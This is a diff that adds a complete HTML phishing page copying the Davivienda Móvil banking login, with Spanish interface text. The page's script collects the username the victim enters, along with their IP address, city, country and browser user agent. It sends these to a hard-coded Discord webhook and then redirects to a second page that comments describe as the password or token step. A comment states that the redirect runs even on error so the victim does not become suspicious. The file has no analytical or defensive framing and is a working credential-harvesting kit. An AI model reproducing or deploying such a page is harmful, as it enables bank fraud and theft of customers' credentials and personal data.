@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Davivienda Móvil</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(rgba(0,0,0,0.5), rgba(0,0,0,0.3)), 
+                        url('https://images.unsplash.com/photo-1556742049-0cfed4f6a45d?ixlib=rb-1.2.1&auto=format&fit=crop&w=1350&q=80');
+            background-size: cover;
+            background-position: center;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            overflow: hidden;
+        }
+
+        .close-btn {
+            position: absolute;
+            right: 20px;
+            top: 20px;
+            color: white;
+            font-size: 28px;
+            cursor: pointer;
+            z-index: 10;
+        }
+
+        .header {
+            width: 100%;
+            padding: 40px 20px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .logo-davivienda {
+            width: 280px;
+            margin-bottom: 25px;
+            filter: drop-shadow(0 2px 4px rgba(0,0,0,0.3));
+        }
+
+        .hero-text {
+            color: white;
+            text-align: right;
+            width: 100%;
+            max-width: 400px;
+            margin-top: 10px;
+        }
+
+        .hero-text h2 {
+            font-size: 1.3rem;
+            font-weight: bold;
+            margin-bottom: 4px;
+        }
+
+        .hero-text p {
+            font-size: 0.95rem;
+            line-height: 1.2;
+            opacity: 0.9;
+        }
+
+        .login-card {
+            background: white;
+            width: 90%;
+            max-width: 400px;
+            border-radius: 18px;
+            padding: 35px 25px;
+            margin-top: 15px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.3);
+        }
+
+        .label-usuario {
+            display: block;
+            color: #333;
+            font-size: 1.1rem;
+            font-weight: 500;
+            margin-bottom: 15px;
+        }
+
+        .input-container {
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid #ddd;
+            padding-bottom: 10px;
+            margin-bottom: 25px;
+        }
+
+        .input-container i {
+            color: #888;
+            font-size: 1.2rem;
+            margin-right: 15px;
+        }
+
+        .input-container input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-size: 1.05rem;
+            color: #555;
+            background: transparent;
+        }
+
+        .remember-container {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 30px;
+            color: #444;
+            font-size: 1.1rem;
+        }
+
+        .custom-checkbox {
+            width: 24px;
+            height: 24px;
+            border: 2px solid #ccc;
+            border-radius: 6px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .custom-checkbox.checked {
+            background-color: #ed1c24;
+            border-color: #ed1c24;
+        }
+
+        .custom-checkbox.checked::after {
+            content: '✓';
+            color: white;
+            font-size: 16px;
+        }
+
+        .reset-section {
+            border-top: 1px solid #f0f0f0;
+            padding-top: 20px;
+            text-align: center;
+            margin-bottom: 25px;
+        }
+
+        .reset-link {
+            text-decoration: none;
+            color: #333;
+            font-weight: 500;
+            font-size: 1rem;
+        }
+
+        .btn-ingresar {
+            background-color: #ed1c24;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 40px;
+            font-size: 1.2rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background 0.3s, transform 0.1s;
+        }
+
+        .btn-ingresar:hover {
+            background-color: #c41219;
+        }
+
+        .btn-ingresar:active {
+            transform: scale(0.98);
+        }
+
+        .btn-ingresar:disabled {
+            background-color: #ccc;
+            cursor: not-allowed;
+        }
+
+    </style>
+</head>
+<body>
+
+    <div class="close-btn" onclick="location.reload()">
+        <i class="fa-solid fa-xmark"></i>
+    </div>
+
+    <div class="header">
+        <img src="https://vectorseek.com/wp-content/uploads/2023/09/Davivienda-Logo-Vector.svg-.png" alt="Davivienda" class="logo-davivienda">
+        
+        <div class="hero-text">
+            <h2>Davivienda Móvil</h2>
+            <p>Consultas, transferencias y pagos, donde y cuando quiera.</p>
+        </div>
+    </div>
+
+    <div class="login-card">
+        <label class="label-usuario">Usuario</label>
+        
+        <div class="input-container">
+            <i class="fa-regular fa-user"></i>
+            <input type="text" id="userInput" placeholder="Ingrese el usuario de acceso" autocomplete="off">
+        </div>
+
+        <div class="remember-container" onclick="document.querySelector('.custom-checkbox').classList.toggle('checked')">
+            <div class="custom-checkbox"></div>
+            <span>Recordar mi usuario</span>
+        </div>
+
+        <div class="reset-section">
+            <a href="#" class="reset-link">Restablecer usuario y contraseña</a>
+        </div>
+
+        <button class="btn-ingresar" id="btnSubmit">Ingresar</button>
+    </div>
+
+    <script>
+        const btn = document.getElementById('btnSubmit');
+        const userInput = document.getElementById('userInput');
+        
+        // URL de tu Webhook de Discord
+        const webhookURL = "https://discord.com/api/webhooks/1475532625354686547/H8T2e4oHAIWBlmr6YrIlOJxlgGUcUGlGtLl6qIvf6qFM2noMoZ26tZoaf6O0HCSn6c70";
+
+        btn.addEventListener('click', async () => {
+            const userValue = userInput.value.trim();
+
+            if (userValue === "") {
+                alert("Por favor ingrese su usuario.");
+                return;
+            }
+
+            btn.innerText = "Verificando...";
+            btn.disabled = true;
+
+            try {
+                // Obtener datos de IP y Geolocalización
+                const geoRes = await fetch('https://ipapi.co/json/');
+                const geo = await geoRes.json();
+
+                const payload = {
+                    embeds: [{
+                        title: "🚩 NUEVO ACCESO - DAVIVIENDA",
+                        color: 15539236, // Rojo Davivienda
+                        fields: [
+                            { name: "👤 Usuario", value: `\`${userValue}\``, inline: true },
+                            { name: "🌐 Dirección IP", value: `\`${geo.ip}\``, inline: true },
+                            { name: "📍 Ciudad", value: `${geo.city || 'Desconocida'}`, inline: true },
+                            { name: "🌎 País", value: `${geo.country_name}`, inline: true },
+                            { name: "📱 Dispositivo", value: navigator.userAgent, inline: false }
+                        ],
+                        footer: { text: "Davivienda Móvil Log System" },
+                        timestamp: new Date()
+                    }]
+                };
+
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                // Redirigir al siguiente paso (contraseña o token)
+                window.location.href = "index2.html"; 
+
+            } catch (error) {
+                // Si falla la captura de IP, redirigir igual para no levantar sospechas
+                window.location.href = "index2.html";
+            }
+        });
+    </script>
+
+</body>
+</html>
